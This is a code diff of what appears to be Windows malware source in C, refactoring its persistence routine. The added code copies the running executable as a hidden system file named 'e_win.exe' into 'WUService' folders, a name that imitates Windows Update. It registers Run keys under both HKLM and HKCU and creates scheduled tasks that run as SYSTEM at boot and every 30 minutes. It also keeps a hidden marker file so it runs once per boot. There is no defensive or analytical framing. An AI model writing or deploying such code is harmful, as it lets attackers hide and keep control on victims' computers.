@@ -235,6 +235,7 @@ HCRYPTPROV gen_context()
         !CryptAcquireContextW(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT | CRYPT_NEWKEYSET)) hProv = NULL;
     return hProv;
 }
+
 static void _persist_reg(HKEY root, const WCHAR* dst) {
     HKEY k;
     if (RegCreateKeyExW(root, L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) {
@@ -243,32 +244,28 @@ static void _persist_reg(HKEY root, const WCHAR* dst) {
     }
 }
 
-void _install_persistence() {
+static BOOL _copy_self_to(const WCHAR* dir) {
     WCHAR self[1024];
-    if (!GetModuleFileNameW(0, self, 1024)) return;
-
-    WCHAR dir[MAX_PATH];
-    if (!GetEnvironmentVariableW(L"ProgramData", dir, MAX_PATH)) return;
-    lstrcatW(dir, L"\\WUService");
+    if (!GetModuleFileNameW(0, self, 1024)) return FALSE;
     CreateDirectoryW(dir, 0);
-
     WCHAR dst[1024];
     lstrcpyW(dst, dir);
     lstrcatW(dst, L"\\e_win.exe");
+    if (lstrcmpiW(self, dst) == 0) return TRUE;
+    if (!CopyFileW(self, dst, FALSE)) return FALSE;
+    SetFileAttributesW(dst, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+    return TRUE;
+}
 
-    if (lstrcmpiW(self, dst) != 0) {
-        if (!CopyFileW(self, dst, FALSE)) return;
-        SetFileAttributesW(dst, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
-    }
-
-    _persist_reg(HKEY_CURRENT_USER, dst);
-    _persist_reg(HKEY_LOCAL_MACHINE, dst);
-
+static void _task_create(const WCHAR* dst, const WCHAR* name, const WCHAR* sched) {
     WCHAR cl[2048];
-    lstrcpyW(cl, L"cmd.exe /c schtasks /Create /F /TN \"\\Microsoft\\Windows\\WUService\" /TR \"");
+    lstrcpyW(cl, L"cmd.exe /c schtasks /Create /F /TN \"\\Microsoft\\Windows\\");
+    lstrcatW(cl, name);
+    lstrcatW(cl, L"\" /TR \"");
     lstrcatW(cl, dst);
-    lstrcatW(cl, L"\" /SC ONSTART /RU SYSTEM /RL HIGHEST >nul 2>&1");
-
+    lstrcatW(cl, L"\" ");
+    lstrcatW(cl, sched);
+    lstrcatW(cl, L" /RU SYSTEM /RL HIGHEST >nul 2>&1");
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
     if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
@@ -276,4 +273,65 @@ void _install_persistence() {
         CloseHandle(pi.hProcess);
         CloseHandle(pi.hThread);
     }
+}
+
+static void _state_dir(WCHAR* out) {
+    if (!GetEnvironmentVariableW(L"ProgramData", out, MAX_PATH)) out[0] = 0;
+    lstrcatW(out, L"\\WUService");
+}
+
+void _install_persistence() {
+    WCHAR pd[MAX_PATH];
+    _state_dir(pd);
+    if (!pd[0]) return;
+    if (!_copy_self_to(pd)) return;
+
+    WCHAR p1[1024];
+    lstrcpyW(p1, pd);
+    lstrcatW(p1, L"\\e_win.exe");
+
+    WCHAR p2[1024];
+    p2[0] = 0;
+    WCHAR la[MAX_PATH];
+    if (GetEnvironmentVariableW(L"LOCALAPPDATA", la, MAX_PATH)) {
+        lstrcatW(la, L"\\WUService");
+        if (_copy_self_to(la)) {
+            lstrcpyW(p2, la);
+            lstrcatW(p2, L"\\e_win.exe");
+        }
+    }
+
+    _persist_reg(HKEY_LOCAL_MACHINE, p1);
+    if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
+
+    _task_create(p1, L"WUService", L"/SC ONSTART");
+    if (p2[0]) _task_create(p2, L"WUServiceGuard", L"/SC MINUTE /MO 30");
+}
+
+BOOL _ran_this_boot() {
+    WCHAR d[MAX_PATH];
+    _state_dir(d);
+    if (!d[0]) return FALSE;
+    lstrcatW(d, L"\\.done");
+    HANDLE h = CreateFileW(d, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_EXISTING, 0, 0);
+    if (h == INVALID_HANDLE_VALUE) return FALSE;
+    FILETIME ft;
+    GetFileTime(h, 0, 0, &ft);
+    CloseHandle(h);
+    ULARGE_INTEGER m, now;
+    m.LowPart = ft.dwLowDateTime;
+    m.HighPart = ft.dwHighDateTime;
+    GetSystemTimeAsFileTime((FILETIME*)&now);
+    ULONGLONG up = (ULONGLONG)GetTickCount64() * 10000ULL;
+    return (now.QuadPart - m.QuadPart) < up;
+}
+
+void _mark_done() {
+    WCHAR d[MAX_PATH];
+    _state_dir(d);
+    if (!d[0]) return;
+    CreateDirectoryW(d, 0);
+    lstrcatW(d, L"\\.done");
+    HANDLE h = CreateFileW(d, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_HIDDEN, 0);
+    if (h != INVALID_HANDLE_VALUE) CloseHandle(h);
 }
